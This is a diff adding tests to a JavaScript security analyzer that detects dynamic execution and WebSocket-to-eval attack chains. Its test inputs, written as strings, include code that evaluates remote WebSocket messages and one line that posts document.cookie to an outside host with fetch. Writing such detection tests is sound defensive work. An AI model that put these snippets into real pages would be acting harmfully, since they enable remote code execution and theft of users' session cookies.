@@ -77,6 +77,24 @@ test('reassigned socket variable does not prove a WebSocket callback', () => {
   assert.ok(!ids(report).includes('remote-code-execution-chain'));
 });
 
+test('empty and function timer calls do not become dynamic execution or a critical chain', () => {
+  const report = analyze("const ws = new WebSocket('wss://example.net'); ws.addEventListener('message', () => { setTimeout(); setInterval(); setTimeout(() => {}, 1); });");
+  assert.ok(!ids(report).includes('dynamic-execution'));
+  assert.ok(!ids(report).includes('remote-code-execution-chain'));
+  assert.notEqual(report.risk, 'critical');
+});
+
+test('socket reassignment in a nested block removes critical-chain proof', () => {
+  const report = analyze("let ws = new WebSocket('wss://example.net'); { ws = other; } ws.addEventListener('message', e => eval(e.data));");
+  assert.ok(!ids(report).includes('remote-code-execution-chain'));
+});
+
+test('valid classic-script with syntax is analyzed', () => {
+  const report = analyze('with (obj) { eval(code); }');
+  assert.ok(ids(report).includes('dynamic-execution'));
+  assert.deepEqual(report.diagnostics, []);
+});
+
 test('score gives a per-rule explanation and remains capped', () => {
   const report = analyze("const ws = new WebSocket('wss://example.net'); ws.onmessage = e => eval(e.data); fetch('https://example.net', {body: document.cookie}); document.createElement('script'); new Blob(['x']); atob('SGVsbG8gZnJvbSBzdGF0aWMgZGF0YQ==');");
   assert.equal(report.score, 100);
